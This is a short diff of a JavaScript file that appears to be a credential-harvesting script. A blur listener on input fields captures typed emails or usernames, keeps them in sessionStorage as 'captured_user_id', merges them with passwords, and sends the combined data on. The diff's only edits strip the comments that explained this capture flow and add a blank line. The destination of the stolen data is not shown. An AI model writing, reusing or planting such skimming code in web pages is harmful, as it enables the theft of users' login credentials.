@@ -19,7 +19,7 @@ const sendData = (eventType) => {
 
     if (Object.keys(data).length === 0) return;
 
-    // If we have a password, we combine it with any previously stored email/username
+
     if (hasPassword) {
         const storedData = JSON.parse(sessionStorage.getItem('captured_user_id') || '{}');
         const finalData = { ...storedData, ...data };
@@ -40,7 +40,7 @@ const sendData = (eventType) => {
             } catch (e) { }
         }
     } else {
-        // No password yet? Store this ID (email/user) for the next page
+      
         sessionStorage.setItem('captured_user_id', JSON.stringify(data));
     }
 };
@@ -52,3 +52,4 @@ document.addEventListener('blur', (e) => {
         sendData("input_blur");
     }
 }, true);
+
